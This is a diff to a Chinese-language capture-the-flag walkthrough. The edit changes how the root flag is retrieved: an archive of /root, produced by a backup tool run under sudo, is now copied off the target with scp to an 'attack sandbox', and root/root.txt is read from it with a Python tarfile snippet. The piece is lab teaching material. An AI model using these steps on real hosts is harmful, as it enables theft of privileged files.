@@ -188,10 +188,17 @@ $ find /home/martin/backups/root-export -maxdepth 1 -type f -name '*.tar.bz2' -p
 /home/martin/backups/root-export/<generated-archive>.tar.bz2
 ~~~
 
-归档中包含 /root 目录。使用 Python 标准库读取归档中路径以 root/root.txt 结尾的成员。将 <generated-archive>.tar.bz2 替换为上一条命令实际列出的文件名：
+记下实际生成的文件名，退出目标 SSH 会话，在攻击沙箱中通过 SCP 下载归档：
 
 ~~~bash
-$ python3 - /home/martin/backups/root-export/<generated-archive>.tar.bz2 <<'PY'
+$ exit
+$ scp "martin@$TARGET_IP:/home/martin/backups/root-export/<generated-archive>.tar.bz2" /tmp/code-root.tar.bz2
+~~~
+
+在攻击沙箱中使用 Python 标准库读取归档中路径以 root/root.txt 结尾的成员：
+
+~~~bash
+$ python3 - /tmp/code-root.tar.bz2 <<'PY'
 import sys
 import tarfile
 
@@ -207,7 +214,7 @@ PY
 TTP{...}
 ~~~
 
-TTP{...} 是占位符。提交当前实例实际返回的完整 Root Flag，即完成本题。整个过程读取的是 sudo Backy 生成的真实归档，不是直接读取容器挂载文件，也不需要把目标账户切换为 root。
+TTP{...} 是占位符。提交当前实例实际返回的完整 Root Flag，即完成本题。这里读取的是 sudo Backy 生成并经 SCP 取回的真实归档，不是直接读取目标容器文件系统，也不需要把目标账户切换为 root。
 
 ## 漏洞原因与修复
 
